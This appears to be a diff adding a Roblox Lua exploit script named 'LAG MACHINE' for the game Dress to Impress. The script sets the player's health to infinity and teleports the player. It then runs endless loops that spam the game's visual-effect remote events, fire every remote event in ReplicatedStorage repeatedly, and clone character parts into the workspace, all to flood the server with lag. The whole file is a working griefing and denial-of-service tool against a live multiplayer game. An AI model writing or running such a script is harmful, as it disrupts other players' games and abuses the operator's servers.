@@ -1,0 +1,115 @@
+-- Dressing to Impress - LAG MACHINE
+-- Pick your outfit in the lobby, then run this script
+
+local Players = game:GetService("Players")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+
+local plr = Players.LocalPlayer
+local char = plr.Character or plr.CharacterAdded:Wait()
+local hrp = char:WaitForChild("HumanoidRootPart")
+
+-- Keep character alive
+local humanoid = char:WaitForChild("Humanoid")
+humanoid.MaxHealth = math.huge
+humanoid.Health = math.huge
+
+-- Teleport to runway spawn
+local runway = workspace:WaitForChild("Locators"):WaitForChild("Runway")
+local spawn = runway:WaitForChild("Spawn")
+hrp.CFrame = spawn.CFrame + Vector3.new(0, 3, 0)
+task.wait(1)
+
+local mode = "spin"
+local distanceX = 10
+local distanceY = -1
+local addon = true
+local angle = 0
+
+-- ALL known Dress to Impress VFX names
+local vfxNames = {
+	"Gassy", "WaterPose", "Sparkle", "Confetti", "Firework",
+	"Hearts", "Stars", "Bubbles", "Glitter", "Smoke",
+	"Explosion", "Lightning", "FairyDust", "Rainbow", "Neon",
+	"Flame", "Ice", "Thunder", "Magic", "Disco",
+	"Pose1", "Pose2", "Pose3", "Pose4", "Pose5",
+	"Runway1", "Runway2", "Runway3", "Runway4", "Runway5",
+	"Effect1", "Effect2", "Effect3", "Effect4", "Effect5",
+}
+
+-- Distance oscillator
+task.spawn(function()
+	while task.wait() do
+		distanceX = addon and distanceX + 1 or distanceX - 1
+		if distanceX >= 60 then
+			addon = false
+		elseif distanceX <= 5 then
+			addon = true
+		end
+	end
+end)
+
+-- Wait for runway camera
+local camera3 = runway:WaitForChild("Camera3")
+
+-- Fire VFX safely
+local function fireVFX(name)
+	pcall(function()
+		ReplicatedStorage.RemoteEvents.AddVFX:FireServer(name)
+		ReplicatedStorage.RemoteEvents.EmitVFX:FireServer(name)
+	end)
+end
+
+-- Fire ALL VFX every frame
+local function spamAllVFX()
+	for _, name in ipairs(vfxNames) do
+		fireVFX(name)
+	end
+end
+
+-- Duplicate character parts for more lag
+task.spawn(function()
+	while task.wait(2) do
+		pcall(function()
+			for _, part in ipairs(char:GetDescendants()) do
+				if part:IsA("BasePart") then
+					local clone = part:Clone()
+					clone.Anchored = true
+					clone.CanCollide = false
+					clone.Parent = workspace
+					game:GetService("Debris"):AddItem(clone, 3)
+				end
+			end
+		end)
+	end
+end)
+
+-- Fire remote events rapidly
+task.spawn(function()
+	while task.wait() do
+		pcall(function()
+			for _, v in ipairs(ReplicatedStorage:GetDescendants()) do
+				if v:IsA("RemoteEvent") then
+					for i = 1, 5 do
+						v:FireServer()
+					end
+				end
+			end
+		end)
+	end
+end)
+
+-- Main lag loop
+if mode == "spin" then
+	while task.wait() do
+		angle += math.rad(15)
+
+		-- Spam ALL VFX multiple times per frame
+		for i = 1, 10 do
+			spamAllVFX()
+		end
+
+		-- Move character
+		hrp.CFrame = CFrame.new(camera3.Position + Vector3.new(distanceX, distanceY, 0)) *
+			CFrame.Angles(angle, angle, 0)
+	end
+end
